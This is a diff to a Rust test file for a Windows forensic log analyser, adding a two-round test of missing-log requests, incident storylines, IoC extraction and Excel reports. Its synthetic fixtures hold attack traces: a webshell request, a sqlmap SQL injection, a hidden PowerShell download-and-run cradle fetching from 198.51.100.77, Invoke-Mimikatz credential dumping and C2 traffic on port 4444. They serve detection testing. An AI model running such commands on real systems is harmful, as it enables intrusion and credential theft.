@@ -510,7 +510,7 @@ fn full_onprem_breach_scenario_evtx_exchange_iis_xml_and_excel_report() -> Resul
 
     assert!(fs::read_to_string(&md_path).map_err(|e| e.to_string())?.contains("AD-DCSYNC-001"));
     assert!(fs::read_to_string(&csv_path).map_err(|e| e.to_string())?.contains("EXCH-WEBSHELL-004"));
-    assert!(fs::read_to_string(&json_path).map_err(|e| e.to_string())?.contains("fdai.log_win_dfir.v3"));
+    assert!(fs::read_to_string(&json_path).map_err(|e| e.to_string())?.contains("fdai.log_win_dfir.v4"));
 
     let _ = fs::remove_dir_all(&dir);
     Ok(())
@@ -1066,7 +1066,7 @@ fn v3_fdai_241_signatures_multi_os_geoip_ioc_zero_crash_and_checklist_end_to_end
         ..AnalyzeOptions::default()
     })?;
 
-    assert_eq!(report.schema, "fdai.log_win_dfir.v3");
+    assert_eq!(report.schema, "fdai.log_win_dfir.v4");
     assert_eq!(
         report.skipped_files_count, 1,
         "corrupted.zip must be safely skipped without halting the run"
@@ -1132,6 +1132,179 @@ fn v3_fdai_241_signatures_multi_os_geoip_ioc_zero_crash_and_checklist_end_to_end
     }
 
     let _ = fs::remove_dir_all(&dir);
+    Ok(())
+}
+
+#[test]
+fn v4_corroboration_missing_logs_multi_round_merge_storyline_iocs_and_artifacts() -> Result<(), String> {
+    use fdai_contracts::xlsx_workbook::WorkbookLocale;
+    use fdai_log_win::collector_script::render_windows_collector_ps1;
+    use fdai_log_win::text_reports::{render_ioc_csv, render_terminal_summary};
+    use fdai_log_win::xlsx_report::{render_onprem_xlsx_bytes, XlsxReportOptions};
+    use fdai_log_win::{merge_unique_paths, parse_multi_input_paths};
+
+    // 1. Multi-path input parser & deduplicating merge
+    let parsed_semi = parse_multi_input_paths(r#" "C:\Case 1\Web" ; "C:\Case 1\AD" "#);
+    assert_eq!(parsed_semi.len(), 2);
+    let parsed_dnd = parse_multi_input_paths(r#""C:\Case 1\Web" "C:\Case 1\DC01""#);
+    assert_eq!(parsed_dnd.len(), 2);
+
+    let dir_r1 = make_temp_dir("v4-round1-web")?;
+    let dir_r2 = make_temp_dir("v4-round2-extra")?;
+
+    // 2. Round 1: ONLY IIS web attack logs on WEB01 (no Security.evtx / Sysmon / PowerShell / HTTPERR)
+    let iis_r1 = "\
+#Software: Microsoft Internet Information Services 10.0\r\n\
+#Version: 1.0\r\n\
+#Fields: date time s-computername cs-method cs-uri-stem cs-uri-query c-ip cs-username cs(User-Agent) sc-status sc-substatus sc-win32-status sc-bytes cs-bytes time-taken\r\n\
+2026-12-16 01:10:00 WEB01 POST /aspnet_client/system_web/shell.aspx cmd=whoami 198.51.100.77 - curl/8.0 200 0 0 1240 420 520\r\n\
+2026-12-16 01:10:05 WEB01 GET /api/search q=1%20UNION%20SELECT%20@@version-- 198.51.100.77 - sqlmap/1.8 500 0 0 420 200 180\r\n";
+    fs::write(dir_r1.join("u_ex261216.log"), iis_r1).map_err(|e| e.to_string())?;
+
+    let mut inputs = vec![dir_r1.clone()];
+    let report1 = run_onprem_analysis(&AnalyzeOptions {
+        inputs: inputs.clone(),
+        analysis_round: 1,
+        quiet: true,
+        ..AnalyzeOptions::default()
+    })?;
+
+    assert_eq!(report1.schema, "fdai.log_win_dfir.v4");
+    assert_eq!(report1.analysis_round, 1);
+    assert!(
+        report1
+            .missing_log_requests
+            .iter()
+            .any(|r| r.gap_id == "GAP-REQ-WEB-TO-HOST" && r.priority == "CRITICAL"),
+        "Round 1 must request missing Security/Sysmon/PowerShell host logs when web attack is detected: {:?}",
+        report1.missing_log_requests
+    );
+    assert!(
+        report1
+            .missing_log_requests
+            .iter()
+            .any(|r| r.gap_id == "GAP-REQ-IIS-HTTPERR"),
+        "Round 1 must request missing HTTPERR logs when IIS 5xx/web attacks exist"
+    );
+    assert!(
+        !report1.incident_storylines.is_empty(),
+        "Round 1 must reconstruct at least one incident storyline"
+    );
+    assert!(
+        report1
+            .extracted_iocs
+            .iter()
+            .any(|i| i.ioc_type == "IP" && i.value == "198.51.100.77"),
+        "Round 1 must extract attacker external IP 198.51.100.77 as IoC"
+    );
+
+    // Collector script & terminal summary check
+    let ps1 = render_windows_collector_ps1(&report1);
+    assert!(ps1.contains("wevtutil epl") && ps1.contains("SHA256_MANIFEST.txt"));
+    let term_summary = render_terminal_summary(&report1, WorkbookLocale::Ko);
+    assert!(term_summary.contains("교차 검증에 필요한 추가 로그 요청"));
+
+    // Verify Excel workbook contains v4 data-driven sheets and omits empty unrelated sheets
+    let xlsx1 = render_onprem_xlsx_bytes(&report1, &XlsxReportOptions::default())?;
+    let entries1 = extract_zip_entries(&xlsx1.bytes)?;
+    let wb1 = entries1
+        .get("xl/workbook.xml")
+        .ok_or_else(|| String::from("missing xl/workbook.xml"))?;
+    for expected_tab in [
+        "00_침해분석요약",
+        "공격_스토리라인",
+        "추가로그_요청",
+        "추출_IoC_차단목록",
+        "검사_체크리스트",
+        "증거_파일현황",
+    ] {
+        assert!(wb1.contains(expected_tab), "missing v4 tab `{expected_tab}` in {wb1}");
+    }
+    assert!(
+        !wb1.contains("HTTPERR_오류분석"),
+        "empty HTTPERR sheet must NOT be created when no HTTPERR logs were supplied"
+    );
+
+    // 3. Round 2: Operator supplies newly collected extra logs (Security + Sysmon + PS History + pfirewall + netstat)
+    let base_ts = parse_flexible_timestamp_ms("2026-12-16T01:10:00Z")
+        .ok_or_else(|| String::from("invalid test timestamp"))?;
+    let extra_evtx = build_synthetic_evtx(&[
+        (
+            3001,
+            base_ts + 2_000,
+            4688,
+            "Security",
+            "Microsoft-Windows-Security-Auditing",
+            "WEB01",
+            &[
+                ("SubjectUserName", "iis_apppool"),
+                ("ParentProcessName", r"C:\Windows\System32\inetsrv\w3wp.exe"),
+                ("NewProcessName", r"C:\Windows\System32\cmd.exe"),
+                ("CommandLine", r"cmd.exe /c whoami & nltest /domain_trusts"),
+            ],
+        ),
+        (
+            3002,
+            base_ts + 3_000,
+            1,
+            "Microsoft-Windows-Sysmon/Operational",
+            "Microsoft-Windows-Sysmon",
+            "WEB01",
+            &[
+                ("ParentImage", r"C:\Windows\System32\inetsrv\w3wp.exe"),
+                ("Image", r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe"),
+                ("CommandLine", "powershell.exe -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('http://198.51.100.77/p.ps1')"),
+                ("User", "WEB01\\iis_apppool"),
+            ],
+        ),
+    ]);
+    fs::write(dir_r2.join("Security_and_Sysmon.evtx"), &extra_evtx).map_err(|e| e.to_string())?;
+
+    let pfirewall = "\
+#Version: 1.5\r\n\
+#Fields: date time action protocol src-ip dst-ip src-port dst-port size tcpflags tcpsyn tcpack tcpwin icmptype icmpcode info path\r\n\
+2026-12-16 01:10:10 ALLOW TCP 10.10.1.5 198.51.100.77 51200 4444 52 - - - - - - - SEND\r\n";
+    fs::write(dir_r2.join("pfirewall.log"), pfirewall).map_err(|e| e.to_string())?;
+
+    let ps_hist = "Invoke-Mimikatz -DumpCreds\r\nnet group \"Domain Admins\" /domain\r\n";
+    fs::write(dir_r2.join("admin_ConsoleHost_history.txt"), ps_hist).map_err(|e| e.to_string())?;
+
+    let netstat = "  TCP    10.10.1.5:51200        198.51.100.77:4444     ESTABLISHED     4312\r\n";
+    fs::write(dir_r2.join("netstat_ano.txt"), netstat).map_err(|e| e.to_string())?;
+
+    let added = merge_unique_paths(&mut inputs, vec![dir_r2.clone(), dir_r1.clone()]);
+    assert_eq!(added, 1, "merge_unique_paths must deduplicate existing paths");
+
+    let report2 = run_onprem_analysis(&AnalyzeOptions {
+        inputs,
+        analysis_round: 2,
+        quiet: true,
+        ..AnalyzeOptions::default()
+    })?;
+
+    assert_eq!(report2.analysis_round, 2);
+    assert!(
+        !report2
+            .missing_log_requests
+            .iter()
+            .any(|r| r.gap_id == "GAP-REQ-WEB-TO-HOST"),
+        "Round 2 must clear GAP-REQ-WEB-TO-HOST once Security/Sysmon/PS logs are merged: {:?}",
+        report2.missing_log_requests
+    );
+    let r2_rules: Vec<&str> = report2
+        .rule_summaries
+        .iter()
+        .map(|r| r.rule_id.as_str())
+        .collect();
+    assert!(
+        r2_rules.contains(&"NET-SUSPICIOUS-C2-PORT-003"),
+        "pfirewall/netstat C2 port 4444 must be detected in Round 2: {r2_rules:?}"
+    );
+    let ioc_csv = render_ioc_csv(&report2, WorkbookLocale::Ko);
+    assert!(ioc_csv.contains("198.51.100.77") && ioc_csv.contains("ioc_type,value,severity"));
+
+    let _ = fs::remove_dir_all(&dir_r1);
+    let _ = fs::remove_dir_all(&dir_r2);
     Ok(())
 }
 
